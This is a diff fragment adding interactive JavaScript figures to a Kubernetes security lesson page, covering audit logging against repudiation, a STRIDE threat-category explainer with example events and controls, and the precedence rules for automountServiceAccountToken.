+          changes: [["+", "an audit agent on every node"], ["~", "node changes: recorded and alerted"]],
+          metrics: nums("blocked", "evident", "?"), detail: DETAIL[6],
+          state: { focus: ["kubelet", "agent", "store"], nodes: { agent: { hidden: false, badge: "watching", badgeTone: "actual" }, store: show, kubelet: { badge: "change seen", badgeTone: "actual" }, fs: { badge: "read-only", badgeTone: "actual" } },
+            wires: { "kubelet-agent": { label: "file event", narrow: { label: "" } }, "agent-store": { label: "ship", narrow: { label: "" } } },
+            flows: [{ wire: "kubelet-agent", packet: "rec", once: true, period: 1.2 }, { wire: "agent-store", packet: "rec", once: true, delay: 1.3, period: 1.4 }], cycle: 6 } },
+        { name: "Deny", tag: "problem", title: "Break it: \"it wasn't me\"",
+          body: ["The Namespace <code>prod</code> is gone. Somebody deleted it.", "The API server kept no audit log: auditing is off until you configure it. And the whole team shares one admin kubeconfig.", "Every person involved can deny it. That is <b>repudiation</b>: nothing was hidden, there is simply no proof."],
+          changes: [["!", "no record of who deleted <code>prod</code>"]],
+          metrics: nums("blocked", "evident", bad("no proof")), detail: DETAIL[7],
+          state: { focus: ["api", "etcd"], nodes: { agent: show, store: show, api: { tone: "fail", badge: "no audit log", badgeTone: "fail" }, etcd: { badge: "prod: deleted", badgeTone: "plumbing" } },
+            wires: { "api-store": { cut: true, tone: "fail" } },
+            flows: [{ wire: "api-etcd", packet: "id", count: 1, period: 2.6 }] } },
+        { name: "Record", tag: "fix", title: "Fix: audit events, personal identities, a store you trust",
+          body: ["The API server gets an audit policy and writes one event per request: what, when, who, from where.", "Everyone logs in as themselves (lesson 05-01), so <code>user.username</code> is a person.", "The events leave the node at once for a central store that the cluster's admins cannot edit. A log on the machine the attacker controls proves nothing."],
+          changes: [["+", "API audit log: what · when · who · where"], ["~", "the delete: proven"]],
+          metrics: nums("blocked", "evident", "proven"), detail: DETAIL[8],
+          state: { focus: ["api", "store", "agent"], nodes: { agent: { hidden: false, badge: "watching", badgeTone: "actual" }, store: { hidden: false, badge: "who, what, when", badgeTone: "actual" }, api: { badge: "audit on", badgeTone: "actual" } },
+            wires: { "api-store": { label: "audit event", narrow: { label: "" } }, "agent-store": { label: "ship", narrow: { label: "" } } },
+            flows: [{ wire: "api-store", packet: "rec", count: 2, period: 2.6 }, { wire: "agent-store", packet: "rec", count: 1, period: 2.6, phase: 0.5 }] } },
+      ],
+    });
+  }
+
+  K8sLab.onePicture($("one-picture-figure"), "05-06");
+
+  /* ── 3. the STRIDE matrix: a "👁 See it" explainer (figure kind "html"): an event → the letters it belongs to ── */
+  {
+    const P = (cls, text) => `<span class="s-${cls}">${text}</span>`;
+    const ROWS = [
+      { key: "S", name: "Spoofing", prop: "authenticity", ask: "Can someone pretend to be this?", ctl: "mTLS, protected CA, short bound tokens" },
+      { key: "T", name: "Tampering", prop: "integrity", ask: "Can someone change this?", ctl: "TLS, restricted access, signatures, read-only FS, file audit" },
+      { key: "R", name: "Repudiation", prop: "accountability", ask: "Can someone deny having done this?", ctl: "audit logs in a secure store, personal identities" },
+      { key: "I", name: "Information disclosure", short: "Disclosure", prop: "confidentiality", ask: "Can someone read this?", ctl: "encryption at rest, least-privilege RBAC, NetworkPolicy" },
+      { key: "D", name: "Denial of service", short: "Denial", prop: "availability", ask: "Can someone make this unavailable?", ctl: "limits, quotas, API fairness, replicas" },
+      { key: "E", name: "Elevation of privilege", short: "Elevation", prop: "authorization", ask: "Can someone get more rights than given?", ctl: "RBAC, non-root, no privileged Pods, PSA" },
+    ];
+    const EVENTS = {
+      none: { text: "", hits: [], chain: "" },
+      token: { text: "A ServiceAccount token is read from a container and used from outside", hits: ["S"], chain: "The attacker becomes an existing identity. What happens next depends on that identity's RBAC rights." },
+      image: { text: "Someone pushes a changed image over the tag your Deployment uses", hits: ["T"], chain: "Your own cluster now runs the attacker's code. Lesson 05-09: digests and signatures." },
+      shared: { text: "Five admins share one kubeconfig; one of them deletes a Namespace", hits: ["R"], chain: "The audit log names the shared credential, not a person." },
+      backup: { text: "An etcd backup is copied from an open storage bucket", hits: ["I"], chain: "Every Secret of the cluster, readable. Lesson 05-07." },
+      fork: { text: "A Pod starts processes in a loop until the node has no PIDs left", hits: ["D"], chain: "Every Pod on that node suffers. Lesson 05-07." },
+      priv: { text: "A user who may create Pods starts a privileged one and takes over the node", hits: ["E"], chain: "From \"may create Pods\" to root on a machine. Lesson 05-08." },
+      chain: { text: "A stolen token is used to edit a Deployment so that it runs a privileged Pod", hits: ["S", "T", "E"], chain: "Three letters in one attack: spoofing, then tampering, then elevation of privilege. Any one control in the chain would have stopped it." },
+    };
+    K8sLab.explain($("stride-rule"), {
+      says: `Every STRIDE letter is the opposite of one thing you rely on. Ask all six questions of every component and every connection; one real attack often answers "yes" to several.`,
+      readAloud: [{ say: "a threat", key: "threat" }, "is an attack on", { say: "one property you rely on;", key: "prop" }, "you answer it with", { say: "a control", key: "ctl" }, "that prevents it or makes it evident"],
+      symbolsTitle: "Words",
+      symbols: [
+        { symbol: P("fail", "threat"), name: "a way to do harm", key: "threat", means: "One of the six categories. Not a specific bug: a class of attack.", example: "spoofing" },
+        { symbol: P("actual", "property"), name: "what you rely on", key: "prop", means: "The security property the threat breaks.", example: "authenticity: \"this really is the kubelet\"" },
+        { symbol: P("spec", "control"), name: "your answer", key: "ctl", means: "A setting or a process. It prevents the attack, or it makes it evident, or both.", example: "mTLS · an audit log" },
+      ],
+      symbolsRule: `<b>Reading rule:</b> the letters are questions, not findings. "S?" on the arrow kubelet → API server means: can anything else pretend to be that kubelet?`,
+      parts: [
+        { key: "threat", fig: "S T R I D E", means: "The six rows.", depends: "the model: always these six" },
+        { key: "prop", fig: "S T R I D E", means: "The middle column of each row.", depends: "the letter" },
+        { key: "ctl", fig: "out", means: "What you put in place, per letter.", depends: "your system: this is the work" },
+      ],
+      figureTitle: "Sort an event into its letters",
+      figure: { kind: "html", label: "The six STRIDE letters as rows, each with the question it asks and the property it protects; an event lights up the letters it belongs to",
+        data: () => ({ event: "none" }), stages: ["letters", "props", "event"],
+        render: (S, shown, h) => {
+          const E = EVENTS[S.event] || EVENTS.none;
+          const rows = ROWS.map((r, k) => h.row({ fig: r.key, at: 1, n: r.key, label: "", kind: "plumbing",
+            state: shown < 1 ? "off" : (shown >= 3 && E.hits.length ? (E.hits.includes(r.key) ? "bad" : "skip") : undefined),
+            value: `<b>${h.esc(r.name)}</b>` + (shown >= 2 ? ` · <i>${r.prop}</i> · ${h.esc(shown >= 3 && E.hits.includes(r.key) ? r.ctl : r.ask)}` : "") })).join("");
+          const out = shown >= 3 && E.hits.length
+            ? h.out({ fig: "out", at: 3, tone: E.hits.length > 1 ? "bad" : "act", html: `<b>${h.esc(E.text)}</b> → ${E.hits.map((k) => ROWS.find((r) => r.key === k).name).join(" → ")}`, note: E.chain })
+            : (shown >= 3 ? h.out({ fig: "out", at: 3, tone: "plain", html: "Pick an event below to sort it.", note: "A red row shows the control that answers it." }) : "");
+          return rows + out;
+        },
+        values: (S) => { const E = EVENTS[S.event] || EVENTS.none; return { letters: E.hits.join(", ") || "–", n: E.hits.length }; },
+        results: (S) => { const E = EVENTS[S.event] || EVENTS.none; return [{ label: "letters hit", kind: "fail", value: E.hits.join(" ") || "–" }]; } },
+      steps: [
+        { stage: "letters", title: "Six letters", html: `Six categories of threat. Always the same six.` },
+        { stage: "props", title: "Six questions", html: `Each letter asks one question and protects one property.` },
+        { stage: "event", title: "Sort an event", html: `An event belongs to the letters whose question it answers with "yes": <b>{letters}</b>.` },
+      ],
+      whatIf: [
+        { label: "a token is stolen", set: { event: "token" }, step: 2, html: `One red row: <b>{letters}</b>. The row now shows its controls.` },
+        { label: "an image tag is overwritten", set: { event: "image" }, step: 2, html: `<b>{letters}</b>: something was changed.` },
+        { label: "a shared admin file", set: { event: "shared" }, step: 2, html: `<b>{letters}</b>: nothing is hidden, and still nobody can be named.` },
+        { label: "an etcd backup leaks", set: { event: "backup" }, step: 2, html: `<b>{letters}</b>: data was read, not changed.` },
+        { label: "a fork bomb", set: { event: "fork" }, step: 2, html: `<b>{letters}</b>: nothing read, nothing changed, and the node is unusable.` },
+        { label: "a privileged Pod", set: { event: "priv" }, step: 2, html: `<b>{letters}</b>: more rights than were given.` },
+        { label: "a chained attack", set: { event: "chain" }, step: 2, html: `{n} red rows: <b>{letters}</b>. The book: "one threat can often lead to another".` },
+      ],
+      whatIfReset: "Clear the event",
+      whatIfHint: "Pick an event. The rows it belongs to turn red and show their controls; the others are grayed.",
+      why: [
+        `<b>Why categories and not a list of attacks?</b> Attacks change every year; the six ways to do harm do not. A category you never thought about is a whole family of attacks you have no control for.`,
+        `<b>Why per component?</b> "Is the cluster secure?" has no answer. "Can anything pretend to be this kubelet?" has one.`,
+        `<b>Why does one attack hit several letters?</b> Real attacks are chains. That is good news: every link is a place to stop them.`,
+      ],
+      again: [
+        { href: "#stride-2", label: "Scene, step 2", note: "spoofing, with a real token." },
+        { href: "05-07-stride-disclosure-dos.html", label: "05-07", note: "the letters I and D." },
+        { href: "05-08-pod-security.html", label: "05-08", note: "the letter E." },
+      ],
+    });
+  }
+
+  /* ── 4. "does this Pod get a token?": a precedence chain (figure kind "chain") ── */
+  {
+    const P = (cls, text) => `<span class="s-${cls}">${text}</span>`;
+    const say = (v) => (v === "" ? "not set" : `automountServiceAccountToken: ${v}`);
+    K8sLab.explain($("automount-rule"), {
+      says: `Two objects can carry <code>automountServiceAccountToken</code>: the Pod and its ServiceAccount. The <b>Pod's</b> value wins. If neither says anything, the token is mounted.`,
+      readAloud: ["a token is mounted unless", { say: "the Pod says no,", key: "pod" }, "or", { say: "its ServiceAccount says no", key: "sa" }, "and the Pod says nothing;", { say: "by default: yes", key: "def" }],
+      symbolsTitle: "Fields",
+      symbols: [
+        { symbol: P("spec", "Pod"), name: "spec.automountServiceAccountToken", key: "pod", means: "On the Pod (or a Deployment's Pod template). Decides for this Pod only.", example: "false" },
+        { symbol: P("spec", "ServiceAccount"), name: "automountServiceAccountToken", key: "sa", means: "A top-level field of the ServiceAccount object. The default for every Pod that uses it.", example: "false" },
+        { symbol: P("plumbing", "default"), name: "nothing set anywhere", key: "def", means: "The kubelet mounts a token.", example: "true" },
+      ],
+      symbolsRule: `<b>Reading rule:</b> the more specific object wins. This is about the <b>default</b> token only; a <code>projected</code> token volume you write yourself is always mounted.`,
+      parts: [
+        { key: "pod", fig: "pod", means: "Asked first.", depends: "the Pod's manifest" },
+        { key: "sa", fig: "sa", means: "Asked only when the Pod says nothing.", depends: "the ServiceAccount named by <code>serviceAccountName</code>" },
+        { key: "def", fig: "def", means: "The fallback.", depends: "Kubernetes" },
+      ],
+      figureTitle: "Who decides?",
+      figure: { kind: "chain", label: "Three places asked in order for automountServiceAccountToken: the Pod, the ServiceAccount, the default",
+        data: () => ({ pod: "", sa: "" }),
+        rows: [
+          { key: "pod", label: "the Pod's <code>spec</code>", kind: "spec", value: (d) => d.pod, show: (d) => say(d.pod) },
+          { key: "sa", label: "its ServiceAccount", kind: "spec", value: (d) => d.sa, show: (d) => say(d.sa) },
+          { key: "def", label: "the default", kind: "plumbing", value: () => "true", show: () => "mount it" },
+        ],
+        result: { key: "token", label: "Token in the container", kind: "actual", value: (d, row, said) => (said === "false" ? "no" : "yes: readable by every process in it"),
+          why: (d, row) => (row.key === "def" ? "nobody said anything" : `${row.key === "pod" ? "the Pod" : "the ServiceAccount"} decides`) },
+        note: "The default token is the file <code>token</code> in the container's <code>serviceaccount</code> folder." },
+      steps: [
+        { stage: "pod", title: "The Pod", html: `The Pod says: <b>{pod}</b>.` },
+        { stage: "sa", title: "The ServiceAccount", html: `The ServiceAccount says: <b>{sa}</b>.` },
+        { stage: "def", title: "The default", html: `Token in the container: <b>{token}</b> ({token.why}).` },
+      ],
+      whatIf: [
+        { label: "the book's Pod: false on the Pod", set: { pod: "false" }, step: 2, html: `The first row wins. Token: <b>{token}</b> (before: {token.before}).` },
+        { label: "false on the ServiceAccount", set: { sa: "false" }, step: 2, html: `The Pod is silent, so the ServiceAccount decides for every Pod that uses it. Token: <b>{token}</b>.` },
+        { label: "SA false, but the Pod says true", set: { pod: "true", sa: "false" }, step: 2, html: `The Pod wins over its ServiceAccount: <b>{token}</b>. One app that needs the API can opt back in.` },
+        { label: "both false", set: { pod: "false", sa: "false" }, step: 2, html: `Token: <b>{token}</b>. The second row is not even looked at.` },
+      ],
+      whatIfReset: "Back to: nothing set",
+      why: [
+        `<b>Why on the ServiceAccount at all?</b> So a team can make "no token" the default for a whole Namespace by patching its <code>default</code> ServiceAccount once.`,
+        `<b>Why does the Pod win?</b> The one workload that really talks to the API (an operator, a CI runner) must be able to ask for its token without changing everybody else's default.`,
+      ],
+      again: [
+        { href: "#pod-identity", label: "The book's two manifests", note: "no token, and a narrow token." },
+        { href: "#break-it", label: "Break-it B", note: "the token used from outside the Pod." },
+      ],
+    });
+  }
+</script>
+</body>
+</html>
